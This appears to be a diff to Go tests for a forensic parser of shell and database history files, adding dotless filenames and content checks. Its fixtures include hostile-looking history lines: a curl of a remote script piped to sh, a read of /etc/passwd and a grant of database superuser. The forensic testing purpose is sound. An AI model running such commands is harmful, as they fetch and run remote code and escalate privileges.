@@ -26,11 +26,12 @@ func TestDetect_OnlyTheShellHistoryName(t *testing.T) {
 	p := New()
 	for _, ok := range []string{
 		".bash_history", "root/.bash_history", `[root]\root\.bash_history`, "home/alice/.BASH_HISTORY",
-		".ash_history", "root/.ash_history",
-		".zsh_history", "root/.zsh_history",
-		".sh_history", "root/.sh_history",
-		".psql_history", "var/lib/postgresql/.psql_history",
-		".mysql_history", "root/.mysql_history",
+		"bash_history", "Ubuntu/bash_history", "home/alice/bash_history",
+		".ash_history", "root/.ash_history", "ash_history",
+		".zsh_history", "root/.zsh_history", "zsh_history",
+		".sh_history", "root/.sh_history", "sh_history",
+		".psql_history", "var/lib/postgresql/.psql_history", "psql_history", "var/lib/postgresql/psql_history",
+		".mysql_history", "root/.mysql_history", "mysql_history",
 	} {
 		if !p.Detect(ok) {
 			t.Errorf("Detect(%q) = false, want true", ok)
@@ -43,6 +44,73 @@ func TestDetect_OnlyTheShellHistoryName(t *testing.T) {
 	}
 	if p.DetectContent([]byte("ls -la\n")) {
 		t.Error("DetectContent claimed a plain text file; history has no signature and must not be sniffed")
+	}
+}
+
+func TestConfirmContent_AcceptsHistoryAndRejectsBinaryStructuredFiles(t *testing.T) {
+	p := New()
+	for _, valid := range [][]byte{
+		[]byte("ls -la\ncat /etc/passwd\n"),
+		[]byte("#1634550000\nsystemctl start postgresql\n"),
+		[]byte(": 1735450800:0;curl -s http://198.51.100.1/x.sh | sh\n"),
+		[]byte("ALTER USER app WITH SUPERUSER;\n"),
+		[]byte("[ -f /tmp/a ] && echo ok\n"),
+	} {
+		if !p.ConfirmContent(valid) {
+			t.Errorf("ConfirmContent(%q) = false, want true", string(valid))
+		}
+	}
+	for _, invalid := range [][]byte{
+		nil,
+		[]byte("   \n\t\n"),
+		[]byte("\x7fELF\x02\x01\x01\x00"),
+		[]byte("PK\x03\x04zipdata"),
+		[]byte("binary\x00with\x00nuls"),
+		[]byte(`{"FlowId":"F.1","Command":"ls"}`),
+		[]byte(`[{"cmd":"id"}]`),
+		[]byte("<?xml version=\"1.0\"?><root/>"),
+		[]byte("<!DOCTYPE html><html><body>hi</body></html>"),
+		[]byte("<Event><System/></Event>\n"),
+		[]byte("Timestamp,Host,User,Command\n2026-01-01T00:00:00Z,web01,root,id\n"),
+	} {
+		if p.ConfirmContent(invalid) {
+			t.Errorf("ConfirmContent(%q) = true, want false", string(invalid))
+		}
+	}
+}
+
+func TestParse_DotlessHistoryVariants(t *testing.T) {
+	res, err := New().ParseWithContext(
+		writeFile(t, "bash_history", "whoami\nid\n"),
+		parsers.ParseContext{EvidencePath: "Ubuntu/bash_history"},
+	)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(res.Events) != 2 || res.Events[0].ProcessName != "bash" || res.Events[0].Extra["history_shell"] != "bash" {
+		t.Fatalf("dotless bash_history events = %+v", res.Events)
+	}
+
+	zres, err := New().ParseWithContext(
+		writeFile(t, "zsh_history", ": 1735450800:0;uname -a\n"),
+		parsers.ParseContext{EvidencePath: "home/alice/zsh_history"},
+	)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(zres.Events) != 1 || zres.Events[0].ProcessName != "zsh" || zres.Events[0].User != "alice" {
+		t.Fatalf("dotless zsh_history events = %+v", zres.Events)
+	}
+
+	pres, err := New().ParseWithContext(
+		writeFile(t, "psql_history", "SELECT version();\n"),
+		parsers.ParseContext{EvidencePath: "var/lib/postgresql/psql_history"},
+	)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(pres.Events) != 1 || pres.Events[0].ProcessName != "psql" || pres.Events[0].User != "postgres" {
+		t.Fatalf("dotless psql_history events = %+v", pres.Events)
 	}
 }
 
